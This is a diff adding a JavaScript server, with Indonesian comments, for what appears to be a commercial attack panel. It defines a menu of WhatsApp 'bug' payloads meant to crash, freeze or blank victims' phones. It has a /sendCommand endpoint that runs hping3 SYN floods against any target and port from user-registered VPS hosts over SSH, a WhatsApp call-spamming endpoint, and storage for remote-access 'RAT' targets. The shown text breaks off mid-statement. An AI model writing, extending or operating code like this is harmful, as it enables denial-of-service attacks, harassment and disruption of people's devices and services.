@@ -1,0 +1,636 @@
+const originalStdoutWrite = process.stdout.write.bind(process.stdout);
+const originalStderrWrite = process.stderr.write.bind(process.stderr);
+process.on('unhandledRejection', (reason, promise) => {
+  console.log('Unhandled Rejection:', reason);
+});
+
+// ── STARTUP: Generate pairId untuk semua user yang belum punya ───────────────
+(function generateAllPairIds() {
+  try {
+    const db = loadDatabase();
+    let changed = false;
+    for (let i = 0; i < db.length; i++) {
+      if (!db[i].pairId) {
+        db[i].pairId = genPairId();
+        changed = true;
+        console.log(`[STARTUP] pairId generated: ${db[i].username} → ${db[i].pairId}`);
+      }
+    }
+    if (changed) {
+      saveDatabase(db);
+      console.log(`[STARTUP] pairId generation done for ${db.filter(u => u.pairId).length} users`);
+    } else {
+      console.log(`[STARTUP] All users already have pairId`);
+    }
+  } catch(e) {
+    console.error('[STARTUP] pairId generation error:', e.message);
+  }
+})();
+
+
+
+process.on('uncaughtException', (err) => {
+  console.log('Uncaught Exception:', err);
+});
+
+process.stdout.write = (chunk, encoding, callback) => {
+  if (typeof chunk === 'string' && (
+    chunk.includes('Closing stale open session') ||
+    chunk.includes('Closing session') ||
+    chunk.includes('Failed to decrypt message') ||
+    chunk.includes('Session error') ||
+    chunk.includes('Closing open session') ||
+    chunk.includes('Removing old closed'))
+  ) return true;
+  return originalStdoutWrite(chunk, encoding, callback);
+};
+process.stderr.write = (chunk, encoding, callback) => {
+  if (typeof chunk === 'string' && (
+    chunk.includes('Closing stale open session') ||
+    chunk.includes('Closing session:') ||
+    chunk.includes('Failed to decrypt message') ||
+    chunk.includes('Session error:') ||
+    chunk.includes('Closing open session') ||
+    chunk.includes('Removing old closed'))
+  ) return true;
+  return originalStderrWrite(chunk, encoding, callback);
+};
+
+const safeExit = process.exit;
+const { default: makeWASocket, prepareWAMessageMedia, useMultiFileAuthState, DisconnectReason, generateWAMessage, getBuffer, generateWAMessageFromContent, proto, generateWAMessageContent, fetchLatestBaileysVersion, waUploadToServer, generateRandomMessageId, generateMessageTag, jidEncode, getUSyncDevices } = require("@whiskeysockets/baileys");
+const express = require("express");
+const readline = require("readline");
+const crypto = require("crypto");
+const app = express();
+const TelegramBot = require("node-telegram-bot-api");
+const fs = require("fs");
+const path = require('path');
+const pino = require('pino');
+const P = require('pino')
+const axios = require('axios')
+const vm = require('vm')
+const os = require('os');
+const WebSocket = require('ws');
+const http = require('http');
+const server = http.createServer(app); // gunakan Express app
+const wss = new WebSocket.Server({ server });
+let wsClients = {}; // { username: WebSocket }
+let chatList = [];  // { from, to, message, time }
+const CHAT_FILE = 'chat.json';
+const { Client } = require('ssh2');
+const DB_PATH = "./database.json";
+let activeKeys = {};
+const KEY_FILE = path.join(__dirname, 'keyList.json');
+const bugs = [
+  // ===== FC (FORCE CLOSE) GROUP - PALING ATAS =====
+  { bug_id: "fc_inpis", bug_name: "[Ⓧ FC INPIS 𝓣]" },
+  { bug_id: "fc_ios_invis", bug_name: "[Ⓧ FC IOS INVIS 𝓣]" },
+  { bug_id: "fc_no_click_andro", bug_name: "[ Ⓧ FC NOCLICK ANDRO 𝓣 ]" },
+  { bug_id: "Frezee_loca", bug_name: "[Ⓧ FREEZE LOCA 𝓣]" },
+  { bug_id: "fc_one_msg", bug_name: "[Ⓧ FC ONE MSG 𝓣]" },
+  { bug_id: "fc_Infinity", bug_name: "[Ⓧ FC INFINTY 𝓣]" },
+  { bug_id: "fc_new", bug_name: "[Ⓧ FC NEW TRY 𝓣]" },
+  
+  // ===== CRASH GROUP =====
+  { bug_id: "crash_hard", bug_name: "[ Ⓧ CRASH HARD 𝓣 ]" },
+  { bug_id: "crash_home", bug_name: "[ Ⓧ CRASH HOME 𝓣 ]" },
+  { bug_id: "crash_blank", bug_name: "[Ⓧ CRASH AND BLANK AND INVIS 𝓣]" },
+  { bug_id: "crash_hard_2", bug_name: "[Ⓧ CRASH HARD 2 𝓣]" },
+  { bug_id: "crash_ios_invis", bug_name: "[Ⓧ CRASH IOS INVIS 𝓣]" },
+  
+  // ===== BLANK & STUCK GROUP =====
+  { bug_id: "blank", bug_name: "[ Ⓧ BLANK STUCK 𝓣 ]" },
+  { bug_id: "blank_click", bug_name: "[ Ⓧ BLANK CLICK 𝓣 ]" },
+  { bug_id: "stuck_home", bug_name: "[ Ⓧ STUCK HOME 𝓣 ]" },
+  { bug_id: "stuck_home_2", bug_name: "[Ⓧ STUCK HOME 2 𝓣]" },
+  
+  // ===== FREEZE GROUP =====
+  { bug_id: "freeze_invis", bug_name: "[ Ⓧ FREEZE CHAT 𝓣 ]" },
+  { bug_id: "freeze_chat", bug_name: "[ Ⓧ FREEZE INVIS 𝓣 ]" },
+  { bug_id: "freeze_visible", bug_name: "[ Ⓧ FREEZE VISIBLE 𝓣 ]" },
+  { bug_id: "delay_freeze_invis", bug_name: "[ Ⓧ FC CLICK 𝓣 ]" },
+  { bug_id: "freeze_ios", bug_name: "[ Ⓧ FREEZE IOS 𝓣 ]" },
+  { bug_id: "blank_clickk", bug_name: "[Ⓧ BLANK CLICK 𝓣]" },
+  
+  // ===== DELAY GROUP =====
+  { bug_id: "delay", bug_name: "[ Ⓧ DELAY INVISIBLE 𝓣 ]" },
+  { bug_id: "delay_pensi", bug_name: "[ Ⓧ DELAY PENSI 𝓣 ]" },
+  { bug_id: "delay_spam_low", bug_name: "[ Ⓧ DELAY SPAM LOW 𝓣 ]" },
+  { bug_id: "delay_invis", bug_name: "[ Ⓧ DELAY INVIS SPAM 𝓣 ]" },
+  { bug_id: "delay_2", bug_name: "[Ⓧ DELAY 2 𝓣]" },
+  { bug_id: "delay_3", bug_name: "[Ⓧ DELAY 3 𝓣]" },
+  { bug_id: "delay_for_spam", bug_name: "[Ⓧ DELAY FOR SPAM 𝓣]" },
+  
+  // ===== GROUP KILL =====
+  { bug_id: "Crash_notif_andro", bug_name: "[Ⓧ CRASH NOTIF ANDRO 𝓣]" },
+  { bug_id: "buldo_invis", bug_name: "[Ⓧ BULDO INVISIBLE 𝓣]" },
+];
+let cncActive = true; // Flag CNC
+let vpsList = [];
+let vpsConnections = {}
+const VPS_FILE = 'vps.json';
+let sikmanuk = JSON.parse(fs.readFileSync("keyList.json", "utf8"));
+fs.watchFile("keyList.json", () => {
+  console.log("[📂] keyList.json changed, reloading...");
+  sikmanuk = JSON.parse(fs.readFileSync("keyList.json", "utf8"));
+});
+
+
+// Load chat from file
+if (fs.existsSync(CHAT_FILE)) {
+  chatList = JSON.parse(fs.readFileSync(CHAT_FILE, 'utf8'));
+}
+
+// Simpan chat
+function saveChat() {
+  fs.writeFileSync(CHAT_FILE, JSON.stringify(chatList, null, 2));
+}
+
+// Sanitize fungsi
+function sanitize(input) {
+  return String(input)
+    .replace(/[<>]/g, '') // hilangkan tag html
+    .replace(/[\r\n]/g, ' ') // hilangkan newline
+    .slice(0, 250); // batas 250 karakter
+}
+
+const TOKEN = "TOKEN_BOT_LU"; // Ganti dengan token bot kamu
+const bot = new TelegramBot(TOKEN, { polling: true });
+
+const OWNER_ID = 1919139657;
+  
+wss.on('connection', function (ws, req) {
+  let username;
+
+  ws.on('message', function (msg) {
+    try {
+      const data = JSON.parse(msg);
+
+        if (data.type === 'sessionCheck') {
+  const sessionList = JSON.parse(fs.readFileSync("keyList.json", "utf8"));
+  const user = sessionList.find(e => e.sessionKey === data.key);
+
+  if (!user) {
+    ws.send(JSON.stringify({
+      type: "forceLogout",
+      reason: "Invalid key"
+    }));
+    return ws.close();
+  }
+
+  if (user.androidId !== data.androidId) {
+    ws.send(JSON.stringify({
+      type: "forceLogout",
+      reason: "Another device has logged in"
+    }));
+    return ws.close();
+  }
+}
+
+      if (data.type === 'validate') {
+        const session = JSON.parse(fs.readFileSync("keyList.json", "utf8"));
+        const validKey = session.find(e => e.sessionKey === data.key)
+        const validId = session.find(e => e.androidId === data.androidId)
+          
+        if (!validKey) {
+          ws.send(JSON.stringify({
+            type: "myInfo",
+            valid: false,
+            reason: "keyInvalid"
+          }));
+          return ws.close();
+        }
+
+        if (!validId) {
+          ws.send(JSON.stringify({
+            type: "myInfo",
+            valid: false,
+            reason: "androidIdMismatch"
+          }));
+          return ws.close();
+        }
+
+        // Autentikasi sukses
+        ws.send(JSON.stringify({
+          type: "myInfo",
+          valid: true,
+          username: session.username,
+          androidId: session.androidId,
+          role: session.role || "member"
+        }));
+
+            const interval = setInterval(() => {
+            const session = JSON.parse(fs.readFileSync("keyList.json", "utf8"));
+        const validKey = session.find(e => e.sessionKey === data.key)
+        const validId = session.find(e => e.androidId === data.androidId)
+          
+        if (!validKey) {
+          ws.send(JSON.stringify({
+            type: "myInfo",
+            valid: false,
+            reason: "keyInvalid"
+          }));
+          return ws.close();
+        }
+
+        if (!validId) {
+          ws.send(JSON.stringify({
+            type: "myInfo",
+            valid: false,
+            reason: "androidIdMismatch"
+          }));
+          return ws.close();
+        }
+
+            }, 10000);
+      }
+      if (data.type === 'auth') {
+        username = getUserByKey(data.key);
+         console.log(username)
+        if (!username) return ws.close();
+        wsClients[username] = ws;
+
+        // Kirim chatList awal
+const list = chatList
+  .filter(m => m.from === username || m.to === username)
+  .map(m => (m.from === username ? m.to : m.from));
+
+  ws.send(JSON.stringify({
+    type: "chatList",
+    users: [...new Set(list)],
+  }));
+      }
+
+      if (data.type === 'chat') {
+        const to = data.to;
+        const message = sanitize(data.message);
+if (!username || !to || !message || message.length > 250) return;
+
+        const chat = {
+          from: username,
+          to,
+          message,
+          time: new Date().toISOString()
+        };
+        chatList.push(chat);
+        saveChat();
+
+        // Kirim ke pengirim
+        ws.send(JSON.stringify({ type: 'chat', message: { ...chat, fromMe: true } }));
+
+        // Kirim ke penerima jika online
+        if (wsClients[to]) {
+          wsClients[to].send(JSON.stringify({
+            type: 'chat',
+            message: { ...chat, fromMe: false }
+          }));
+        }
+      }
+
+      if (data.type === 'getMessages') {
+        const withUser = data.with;
+        const messages = chatList
+          .filter(m =>
+            (m.from === username && m.to === withUser) ||
+            (m.from === withUser && m.to === username)
+          )
+          .map(m => ({
+            ...m,
+            fromMe: m.from === username
+          }));
+
+        ws.send(JSON.stringify({ type: 'messages', with: withUser, messages }));
+      }
+    } catch (e) {
+      console.error("WS error:", e.message);
+    }
+  });
+
+  ws.on('close', () => {
+    if (username && wsClients[username]) {
+      delete wsClients[username];
+    }
+  });
+});
+
+// Ganti listen jadi ini:
+const RAT_TARGETS = './rat_targets.json';
+const RAT_LIVE    = {};  // in-memory live frames
+
+function readRat(f) {
+  try { return JSON.parse(fs.existsSync(f) ? fs.readFileSync(f,'utf8')||'[]' : '[]'); } catch { return []; }
+}
+function saveRat(f,d) { try { fs.writeFileSync(f, JSON.stringify(d,null,2)); } catch(_) {} }
+
+
+const PORT = 2076;
+
+// Single server listen (HTTP + WebSocket pada port yang sama)
+server.listen(PORT, () => {
+  console.log(`🚀 Server aktif di http://minzxzephyrine.sistems.my.id:${PORT}`);
+  startUserSessions();
+});
+
+
+
+
+app.use(express.urlencoded({ extended: false }));
+app.use(express.json());
+// ===== Rate Limit Middleware (20 req/detik per token) =====
+const rateLimitMap = {};
+function rateLimiter(req, res, next) {
+  const key = (req.query && req.query.key) || (req.body && req.body.key) || null;
+  if (!key) return next();
+
+  const now = Date.now();
+  if (!rateLimitMap[key]) rateLimitMap[key] = [];
+
+  rateLimitMap[key] = rateLimitMap[key].filter(ts => now - ts < 1000);
+  rateLimitMap[key].push(now);
+
+  if (rateLimitMap[key].length > 20) {
+    const db = loadDatabase();
+    const user = db.find(u => u.username === (activeKeys[key]?.username || "unknown"));
+    console.warn(`[🚫 RATE LIMIT] Token '${key}' (${user?.username || 'unknown'}) melebihi batas 20 req/detik.`);
+
+    return res.status(429).json({
+      valid: false,
+      rateLimit: true,
+      message: "Terlalu banyak permintaan! Maksimal 20 request per detik.",
+    });
+  }
+
+  next();
+}
+
+app.use(rateLimiter);
+
+
+app.use((req, res, next) => {
+  res.header("Access-Control-Allow-Origin", "*"); // atau ganti * dengan domain spesifik
+  res.header("Access-Control-Allow-Methods", "GET, POST, OPTIONS");
+  res.header("Access-Control-Allow-Headers", "Content-Type");
+  next();
+});
+
+
+if (fs.existsSync(KEY_FILE)) {
+  try {
+    const rawData = fs.readFileSync(KEY_FILE, 'utf8');
+    const parsed = JSON.parse(rawData); // ini array
+
+    for (const user of parsed) {
+      if (user.sessionKey && user.username && user.lastLogin) {
+        const created = new Date(user.lastLogin).getTime();
+        const expires = created + 10 * 60 * 1000; // +10 menit
+
+        activeKeys[user.sessionKey] = {
+          username: user.username,
+          created,
+          expires,
+        };
+      }
+    }
+
+    console.log("✅ activeKeys loaded from keyList.json.");
+  } catch (err) {
+    console.error("❌ Failed to load keyList.json:", err.message);
+  }
+}
+
+
+function connectToAllVPS() {
+  if (!cncActive) return;
+
+  console.log("🔄 Connecting to all VPS servers...");
+
+  for (const vps of vpsList) {
+    if (vpsConnections[vps.host]) {
+      console.log(`✅ Already connected to ${vps.host}`);
+      continue;
+    }
+
+    const conn = new Client();
+
+    conn.on('ready', () => {
+      if (!cncActive) {
+        conn.end(); // Langsung tutup kalau CNC tidak aktif
+        return;
+      }
+
+      console.log(`✅ Connected to VPS: ${vps.host}`);
+      vpsConnections[vps.host] = conn;
+
+      // Jika koneksi putus, reconnect otomatis
+      conn.on('close', () => {
+        console.log(`🔌 Disconnected: ${vps.host}`);
+        delete vpsConnections[vps.host];
+
+        if (cncActive) {
+          console.log(`🔁 Reconnecting to ${vps.host} in 5s...`);
+          setTimeout(connectToAllVPS, 5000);
+        }
+      });
+    });
+
+    conn.on('error', (err) => {
+      console.log(`❌ Failed to connect to ${vps.host}: ${err.message}`);
+    });
+
+    conn.connect({
+      host: vps.host,
+      username: vps.username,
+      password: vps.password,
+      readyTimeout: 5000
+    });
+  }
+}
+
+// 🚫 Disconnect semua koneksi (misal saat restart)
+function disconnectAllVPS() {
+  console.log("🛑 Disconnecting all VPS connections...");
+  cncActive = false;
+
+  for (const host in vpsConnections) {
+    vpsConnections[host].end();
+    delete vpsConnections[host];
+  }
+}
+
+// Load VPS list saat server pertama kali jalan
+if (fs.existsSync(VPS_FILE)) {
+  vpsList = JSON.parse(fs.readFileSync(VPS_FILE, 'utf8'));
+  console.log("📥 VPS list loaded.");
+    connectToAllVPS(); // Connect ke semua VPS saat server jalan
+}
+
+// Pantau perubahan file VPS
+fs.watch(VPS_FILE, () => {
+  try {
+    vpsList = JSON.parse(fs.readFileSync(VPS_FILE, 'utf8'));
+    console.log("🔄 VPS list updated.");
+      connectToAllVPS(); // Connect ke semua VPS saat server jalan
+  } catch (e) {
+    console.error("❌ Failed to update VPS list:", e.message);
+  }
+});
+
+// Middleware: Cek sessionKey dan ambil username
+function getUserByKey(key) {
+  const keyInfo = activeKeys[key];
+  const db = loadDatabase();
+  const user = db.find(u => u.username === keyInfo.username);
+  return user ? keyInfo.username : null;
+}
+
+// GET /myServer
+app.get("/myServer", (req, res) => {
+  const key = req.query.key;
+  const username = getUserByKey(key);
+  if (!username) return res.status(401).json({ valid: false, error: "Invalid session key" });
+
+  const userVPS = vpsList.filter(vps => vps.owner === username);
+  // APK expects: { servers: [...] }
+  res.json({ valid: true, servers: userVPS });
+});
+
+// POST /addServer
+app.post("/addServer", (req, res) => {
+  const { key, host, username: sshUser, password } = req.body;
+  const owner = getUserByKey(key);
+  if (!owner) return res.status(401).json({ error: "Invalid session key" });
+
+  if (!host || !sshUser || !password) return res.status(400).json({ error: "Missing fields" });
+
+  const newVPS = { host, username: sshUser, password, owner };
+  vpsList.push(newVPS);
+  fs.writeFileSync(VPS_FILE, JSON.stringify(vpsList, null, 2));
+  res.json({ success: true, message: "VPS added" });
+});
+
+// POST /delServer
+app.post("/delServer", (req, res) => {
+  const { key, host } = req.body;
+  const owner = getUserByKey(key);
+  if (!owner) return res.status(401).json({ error: "Invalid session key" });
+
+  const before = vpsList.length;
+  vpsList = vpsList.filter(vps => !(vps.host === host && vps.owner === owner));
+  fs.writeFileSync(VPS_FILE, JSON.stringify(vpsList, null, 2));
+
+  const deleted = before !== vpsList.length;
+  res.json({ success: deleted, message: deleted ? "VPS deleted" : "VPS not found" });
+});
+
+// POST /sendCommand
+app.post("/sendCommand", (req, res) => {
+  const { key, target, port, duration } = req.body;
+  const owner = getUserByKey(key);
+  if (!owner) return res.status(401).json({ error: "Invalid session key" });
+
+  if (!target || !port || !duration) return res.status(400).json({ error: "Missing fields" });
+
+  const userVPS = vpsList.filter(vps => vps.owner === owner);
+  if (userVPS.length === 0) return res.status(400).json({ error: "No VPS available for this user" });
+
+  for (const vps of userVPS) {
+    const conn = vpsConnections[vps.host];
+    if (!conn) {
+      console.log(`❌ Not connected to ${vps.host}`);
+      continue;
+    }
+
+    const command = `screen -dmS hping3 -S --flood ${target} -p ${port}`;
+    const killCmd = `sleep ${duration}; pkill screen`;
+
+    conn.exec(`${command} && ${killCmd}`, (err, stream) => {
+      if (err) return console.error(`❌ Exec error on ${vps.host}:`, err.message);
+      stream.on('close', (code, signal) => {
+        console.log(`✅ Command done on ${vps.host} (code: ${code})`);
+      });
+    });
+  }
+
+  res.json({ success: true, message: `Command sent to ${userVPS.length} VPS` });
+});
+
+
+function loadDatabase() {
+  if (!fs.existsSync(DB_PATH)) {
+    fs.writeFileSync(DB_PATH, JSON.stringify([]));
+    console.log("[🗃️ DB] Database baru dibuat.");
+  }
+  const data = JSON.parse(fs.readFileSync(DB_PATH));
+  return data;
+}
+
+function saveDatabase(data) {
+  fs.writeFileSync(DB_PATH, JSON.stringify(data, null, 2));
+}
+
+function generateKey() {
+  const key = crypto.randomBytes(8).toString("hex");
+  console.log("[🔑 GEN] Key baru dibuat:", key);
+  return key;
+}
+
+function genPairId() {
+  return crypto.randomBytes(8).toString('hex').toUpperCase();
+}
+
+
+function isExpired(user) {
+  const expired = new Date(user.expiredDate) < new Date();
+  console.log(`[⏳ EXP] ${user.username} expired:`, expired);
+  return expired;
+}
+const spamCooldown = {}; // { username: { count, lastReset } }
+const cooldowns = {}; // { username: lastRaidTime }
+
+app.get("/spamCall", async (req, res) => {
+  const { key, target, qty } = req.query;
+
+  const keyInfo = activeKeys[key];
+  if (!keyInfo) return res.json({ valid: false });
+
+  const db = loadDatabase();
+  const user = db.find(u => u.username === keyInfo.username);
+  if (!user || !["reseller", "reseller1", "owner", "vip", "dev"].includes(user.role)) {
+    return res.json({ valid: false, message: "Access denied" });
+  }
+
+  const role = user.role || "member";
+  const maxQty = role === "vip" ? 10 : 5;
+  const callQty = parseInt(qty) || 1;
+
+  if (callQty > maxQty) {
+    return res.json({
+      valid: false,
+      message: `Qty too high. Max allowed for your role (${role}) is ${maxQty}.`
+    });
+  }
+
+  const bizKeys = Object.keys(activeConnections);
+  if (!bizKeys.length) return res.json({ valid: false, message: "No biz socket online" });
+
+  const jid = target.includes("@s.whatsapp.net") ? target : `${target}@s.whatsapp.net`;
+
+  const now = Date.now();
+  const cooldown = spamCooldown[user.username] || { count: 0, lastReset: 0 };
+
+  if (now - cooldown.lastReset > 300_000) {
+    cooldown.count = 0;
+    cooldown.lastReset = now;
+  }
+
+  if (cooldown.count >= 5) {
+    const remaining = 300 - Math.floor((now - cooldown.lastReset) / 1000);
+    return res.json({ valid: false, cooldown: true, message: `Cooldown: wait ${remaining}s` });
+  }
+
+  try {
+      
+    const socketId = bizKeys[Math.floor(Math.random() * bizKeys.length)];
+    const sock = biz[socketId];
+    // 1. Unblock target dulu
+    await sock.updateBlockStatus(jid, "unblock
